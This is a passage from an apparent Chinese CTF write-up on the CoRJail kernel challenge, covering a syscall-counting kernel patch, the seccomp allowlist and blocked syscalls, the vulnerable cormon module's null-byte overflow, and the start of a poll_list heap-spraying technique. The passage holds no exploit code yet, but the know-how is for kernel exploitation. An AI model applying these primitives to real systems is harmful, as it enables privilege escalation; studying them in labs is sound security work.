++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; __SYSCALL_COUNT(__syscall_meta_##sname.syscall_nr);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return __count_sys##sname(__MAP(x, __SC_CAST, __VA_ARGS__));&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;static inline long __count_sys##sname(__MAP(x, __SC_DECL, __VA_ARGS__))
++
++#define SYSCALL_COUNT_DECLARE0(sname) \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;static inline long __count_sys_##sname(void);
++
++#define SYSCALL_COUNT_FUNC0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; __SYSCALL_COUNT(__syscall_meta__##sname.syscall_nr);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return __count_sys_##sname();&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;static inline long __count_sys_##sname(void)
++
++#define SYSCALL_DEFINEx(x, sname, ...)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SYSCALL_METADATA(sname, x, __VA_ARGS__)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SYSCALL_COUNT_DECLAREx(sname, x, __VA_ARGS__)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__SYSCALL_DEFINEx(x, sname, __VA_ARGS__)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SYSCALL_COUNT_FUNCx(sname, x, __VA_ARGS__)
++
++#define SYSCALL_DEFINE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; \
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SYSCALL_COUNT_DECLARE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__SYSCALL_DEFINE0(sname)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\
++&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SYSCALL_COUNT_FUNC0(sname)
+
+.......
+</code></pre>
+<p>着眼于该行，</p>
+<pre><code>+DEFINE_PER_CPU(u64 [NR_syscalls], __per_cpu_syscall_count);</code></pre>
+<p>他会为每个CPU都创建一个 <code>__per_cpu_syscall_count</code>变量用来记录系统调用的次数，具体功能可以参考该篇<a rel="nofollow noopener" href="https://xinqiu.gitbooks.io/linux-insides-cn/content/Concepts/linux-cpu-1.html" target="_blank" rel="noopener noreferrer nofollow">文章</a></p>
+<p>还记得最开始出题人所给出的 <code>README.md</code>吗，我们此时可以使用一下他来看看</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/738b4710b912c8fccc48b7f9ba039245d688214e.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>可以看到其中包含了使用到的系统调用在各个CPU当中的情况，这里暗含的一点就是 <code>D3v17</code>大师给予我们的一个漏洞利用即将用到的系统调用的小提示，可以看到截至目前被使用到的系统调用共有 <code>sys_poll,sys_execve,sys_setxattr,sys_keyctl</code></p>
+<p>若按步骤传递字符串之后效果如下：</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/2f738bd4b31c8701f87df3d2617f9e2f0708ff3f.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>这里给出之前我们提到的过滤规则</p>
+<pre><code>{
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"defaultAction": "SCMP_ACT_ERRNO",
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"defaultErrnoRet": 1,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"syscalls": [
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"names": [ "_llseek", "_newselect", "accept", "accept4", "access", "add_key",&lt;...&gt; ],
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"action": "SCMP_ACT_ALLOW"
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; },
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"names": [ "clone" ],
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"action": "SCMP_ACT_ALLOW",
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"args": [ { "index": 0, "value": 2114060288, "op": "SCMP_CMP_MASKED_EQ" } ]
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;]
+}
+</code></pre>
+<p>这里有很多，是个白名单，我就也不全部贴出，下面是 <code>smallkirby</code>师傅整理出来的部分被禁止的系统调用，其中 <code>msg*</code>系列异常显眼</p>
+<pre><code>msgget
+msgsnd
+msgrcv
+msgctl
+ptrace
+syslog
+uselib
+personality
+ustat
+sysfs
+vhangup
+pivot_root
+_sysctl
+chroot
+acct
+settimeofday
+mount
+umount2
+swapon
+swapoff
+reboot
+sethostname
+setdomainname
+iopl
+ioperm
+create_module
+init_module
+delete_module
+get_kernel_syms
+query_module
+quotactl
+nfsservctl
+getpmsg
+putpmsg
+afs_syscall
+tuxcall
+security
+lookup_dcookie
+clock_settime
+vserver
+mbind
+set_mempolicy
+get_mempolicy
+mq_open
+mq_unlink
+mq_timedsend
+mq_timedreceive
+mq_notify
+mq_getsetattr
+kexec_load
+request_key
+migrate_pages
+unshare
+move_pages
+perf_event_open
+fanotify_init
+name_to_handle_at
+open_by_handle_at
+setns
+process_vm_readv
+process_vm_writev
+kcmp
+finit_module
+kexec_file_load
+bpf
+userfaultfd
+pkey_mprotect
+pkey_alloc
+pkey_free</code></pre>
+<h3 id="48365861_2.漏洞模块">2.漏洞模块</h3>
+<p>这里 <code>D3v17</code>师傅已经在博客当中给出了源码，十分贴心，接下来我们逐步来进行逆向</p>
+<h4 id="48365861_初始化">初始化</h4>
+<pre><code class="language-c">static int init_procfs(void)
+{
+&nbsp; &nbsp; printk(KERN_INFO "[CoRMon::Init] Initializing module...\n");
+
+&nbsp; &nbsp; cormon = proc_create("cormon", 0666, NULL, &cormon_proc_ops);
+
+&nbsp; &nbsp; if (!cormon)
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printk(KERN_ERR "[CoRMon::Error] proc_create() call failed!\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -ENOMEM;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (update_filter(initial_filter))
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -EINVAL;
+
+&nbsp; &nbsp; printk(KERN_INFO "[CoRMon::Init] Initialization complete!\n");
+
+&nbsp; &nbsp; return 0;
+}
+
+static const struct proc_ops cormon_proc_ops = {
+&nbsp; &nbsp; .proc_open&nbsp;&nbsp;= cormon_proc_open,
+&nbsp; &nbsp; .proc_read&nbsp;&nbsp;= seq_read,
+&nbsp; &nbsp; .proc_write = cormon_proc_write
+};
+
+static char initial_filter[] = "sys_execve,sys_execveat,sys_fork,sys_keyctl,sys_msgget,sys_msgrcv"&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"sys_msgsnd,sys_poll,sys_ptrace,sys_setxattr,sys_unshare";
+
+static int update_filter(char *syscalls)
+{
+&nbsp; &nbsp; uint8_t new_filter[NR_syscalls] = { 0 };
+&nbsp; &nbsp; char *name;
+&nbsp; &nbsp; int nr;
+
+&nbsp; &nbsp; while ((name = strsep(&syscalls, ",")) != NULL || syscalls != NULL)
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nr = get_syscall_nr(name);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (nr &lt; 0)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printk(KERN_ERR "[CoRMon::Error] Invalid syscall: %s!\n", name);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return -EINVAL;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;new_filter[nr] = 1;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; memcpy(filter, new_filter, sizeof(filter));
+
+&nbsp; &nbsp; return 0;
+}
+</code></pre>
+<p>这里初始化部分很简单，首先创建 <code>/proc/cormon</code>进程，然后绑定了一个传入的函数表 <code>cormon_proc_ops</code>，其中具体实现我们之后细看，然后他会传入一个初始化的字符串，其中均是用 <code>,</code>隔离的系统调用名，调用我们的 <code>update_filter()</code>函数来更新一个全局过滤器 <code>filter</code>,该过滤器记录了我们使用 <code>cat /proc/cormon_rw</code>所显示的系统调用</p>
+<h4 id="48365861_cormon_proc_open">cormon_proc_open</h4>
+<pre><code class="language-c">static int cormon_proc_open(struct inode *inode, struct&nbsp;&nbsp;file *file)
+{
+&nbsp; &nbsp; return seq_open(file, &cormon_seq_ops);
+}
+
+static struct seq_operations cormon_seq_ops = {
+&nbsp; &nbsp; .start&nbsp;&nbsp;= cormon_seq_start,
+&nbsp; &nbsp; .next&nbsp; &nbsp;= cormon_seq_next,
+&nbsp; &nbsp; .stop&nbsp; &nbsp;= cormon_seq_stop,
+&nbsp; &nbsp; .show&nbsp; &nbsp;= cormon_seq_show
+};</code></pre>
+<p>Nothing special....</p>
+<h4 id="48365861_cormon_proc_write">cormon_proc_write</h4>
+<pre><code class="language-c">static ssize_t cormon_proc_write(struct file *file, const char __user *ubuf, size_t count, loff_t *ppos) 
+{
+&nbsp; &nbsp; loff_t offset = *ppos;
+&nbsp; &nbsp; char *syscalls;
+&nbsp; &nbsp; size_t len;
+
+&nbsp; &nbsp; if (offset &lt; 0)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -EINVAL;
+
+&nbsp; &nbsp; if (offset &gt;= PAGE_SIZE || !count)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return 0;
+
+&nbsp; &nbsp; len = count &gt; PAGE_SIZE ? PAGE_SIZE - 1 : count;
+
+&nbsp; &nbsp; syscalls = kmalloc(PAGE_SIZE, GFP_ATOMIC);
+&nbsp; &nbsp; printk(KERN_INFO "[CoRMon::Debug] Syscalls @ %#llx\n", (uint64_t)syscalls);
+
+&nbsp; &nbsp; if (!syscalls)
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printk(KERN_ERR "[CoRMon::Error] kmalloc() call failed!\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -ENOMEM;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (copy_from_user(syscalls, ubuf, len))
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printk(KERN_ERR "[CoRMon::Error] copy_from_user() call failed!\n");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -EFAULT;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; syscalls[len] = '\x00';
+
+&nbsp; &nbsp; if (update_filter(syscalls))
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;kfree(syscalls);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -EINVAL;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; kfree(syscalls);
+
+&nbsp; &nbsp; return count;
+}</code></pre>
+<p>这里可以看到有一个很明显的 <code>Null Byte</code>溢出，这里大概逻辑就是将我们传入的字符串首先复制到内核空间，这个空间通过 <code>kmalloc</code>获取一个4K大小的块，然后使用 <code>update_filter</code>函数来更新咱们的系统调用显示</p>
+<h4 id="48365861_cormon_seq_start">cormon_seq_start</h4>
+<pre><code>static void *cormon_seq_start(struct seq_file *s, loff_t *pos)
+{
+&nbsp; &nbsp; return *pos &gt; NR_syscalls ? NULL : pos;
+}</code></pre>
+<p>在 <code>seq_read()</code>函数调用时会使用</p>
+<h4 id="48365861_cormon_seq_next">cormon_seq_next</h4>
+<pre><code class="language-c">static void *cormon_seq_next(struct seq_file *s, void *v, loff_t *pos)
+{
+&nbsp; &nbsp; return (*pos)++ &gt; NR_syscalls ? NULL : pos;
+}</code></pre>
+<h4 id="48365861_cormon_seq_stop">cormon_seq_stop</h4>
+<pre><code class="language-c">static void cormon_seq_stop(struct seq_file *s, void *v)
+{
+&nbsp; &nbsp; return;
+}</code></pre>
+<h4 id="48365861_cormon_seq_show">cormon_seq_show</h4>
+<pre><code class="language-c">static int cormon_seq_show(struct seq_file *s, void *pos)
+{
+&nbsp; &nbsp; loff_t nr = *(loff_t *)pos;
+&nbsp; &nbsp; const char *name;
+&nbsp; &nbsp; int i;
+
+&nbsp; &nbsp; if (nr == 0)
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_putc(s, '\n');
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for_each_online_cpu(i)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;seq_printf(s, "%9s%d", "CPU", i);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_printf(s, "\tSyscall (NR)\n\n");
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (filter[nr])
+&nbsp; &nbsp; {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;name = get_syscall_name(nr);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!name)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return 0;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for_each_online_cpu(i)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;seq_printf(s, "%10llu", per_cpu(__per_cpu_syscall_count, i)[nr]);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_printf(s, "\t%s (%lld)\n", name, nr);
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; if (nr == NR_syscalls)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_putc(s, '\n');
+
+&nbsp; &nbsp; return 0;
+}</code></pre>
+<p>该函数即为当我们使用 <code>cat /proc_rw/cormon</code>来显示该文件展现出的打印</p>
+<p>而由于本题已经禁用了 <code>unshare</code> <code>msg*</code>等系统调用，所以我们平时十分常用的 <code>msg_msg</code>结构体也已经无法使用，接下来将会引入一个出题者在Google系统上使用到的一个特殊技术，那就是 <code>poll_list</code>，在这种情况下据出题人所述几乎有一个无限空间越界写的原语</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/3c6d55fbb2fb43161c6ecf4e66a4462309f7d395.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<h2 id="48365861_0x02-poll_list基础">0x02 poll_list基础</h2>
+<p>首先查看man手册</p>
+<pre><code>DESCRIPTION
+&nbsp; &nbsp;&nbsp; &nbsp; poll()&nbsp;&nbsp;performs&nbsp;&nbsp;a&nbsp;&nbsp;similar task to select(2): it waits for one of a set of file descriptors to become ready to perform I/O.&nbsp;&nbsp;The Linux-specific epoll(7) API performs a similar task, but offers features beyond those
+&nbsp; &nbsp;&nbsp; &nbsp; found in poll().
+</code></pre>
+<p>该poll系统调用是用来检测一组文件描述符的活动，当我们每次调用 <code>poll()</code>系统调用时，内核空间将会分配一个 <code>poll_list</code>结构体对象</p>
+<pre><code>int poll(struct pollfd *fds, nfds_t nfds, int timeout);</code></pre>
+<p>其中传递了三个参数</p>
+<ol>
+<li><code>fds</code>: <code>pollfd</code>类型的一个数组</li>
+<li><code>nfds</code>:前面的参数<code>fds</code>中条目的个数</li>
+<li><code>timeout</code>:事件发生的毫秒数</li>
+</ol>
+<p>下面是相关的数据结构</p>
+<pre><code>struct pollfd {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;int fd;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;short int events;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;short int revents;
+};
+
+struct poll_list {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct poll_list *next;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;int len;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct pollfd entries[];
+};</code></pre>
+<p>那么我们该如何分配一个 <code>poll_list</code>对象呢，</p>
+<p>当我们调用 <code>poll()</code>系统调用，这里会调用到 <code>do_sys_poll()</code></p>
+<pre><code class="language-c">static int do_sys_poll(struct pollfd __user *ufds, unsigned int nfds,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; struct timespec64 *end_time)
+{
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct poll_wqueues table;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;int err = -EFAULT, fdcount, len;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* Allocate small arguments on the stack to save memory and be
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;faster - use long to make sure the buffer is aligned properly
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;on 64 bit archs to avoid unaligned access */
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;long stack_pps[POLL_STACK_ALLOC/sizeof(long)];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct poll_list *const head = (struct poll_list *)stack_pps;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;struct poll_list *walk = head;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;unsigned long todo = nfds;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (nfds &gt; rlimit(RLIMIT_NOFILE))
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return -EINVAL;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;len = min_t(unsigned int, nfds, N_STACK_PPS);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for (;;) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; walk-&gt;next = NULL;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; walk-&gt;len = len;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (!len)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (copy_from_user(walk-&gt;entries, ufds + nfds-todo,
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; sizeof(struct pollfd) * walk-&gt;len))
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;goto out_fds;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; todo -= walk-&gt;len;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (!todo)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; len = min(todo, POLLFD_PER_PAGE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; walk = walk-&gt;next = kmalloc(struct_size(walk, entries, len),
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;GFP_KERNEL);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (!walk) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;err = -ENOMEM;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;goto out_fds;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;......</code></pre>
+<p>代码首先是在栈空间当中创建了一个256字节大小的缓冲区，其中能存放 30个 <code>struct pollfd</code>和1个 <code>struct poll_list</code>，如果说我们所需要传入的 <code>pollfd</code>大于30个的话，那么多余的部分将会保存在内核堆上，如果我们精确计算传入的 <code>pollfd</code>个数，那么我们可以分配的范围达到 <code>kmalloc-32 ~ kmalloc-4k</code>之大，也就是说如果我们传入了540个文件描述符的化，他在内核内存空间中的分配会按照下面的分配模式</p>
+<p><code>内核栈30个 + 内核堆510个</code></p>
+<p>该内核堆是从 <code>kmalloc-4k</code>获取，然而如果说我们传入了超过542个文件描述符呢，它同样会开辟适当的内核堆空间进行分配，这里我们做个比方，如果说我们传入542个文件描述符，他的分配情况会如下：</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/f3d3572c11dfa9ecebdce12324d0f703918fc110.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<pre><code class="language-do_sys_poll">&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;....
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;poll_initwait(&table);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fdcount = do_poll(head, &table, end_time);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;poll_freewait(&table);
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;....
+
+out_fds:
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;walk = head-&gt;next;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while (walk) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; struct poll_list *pos = walk;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; walk = walk-&gt;next;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; kfree(pos);
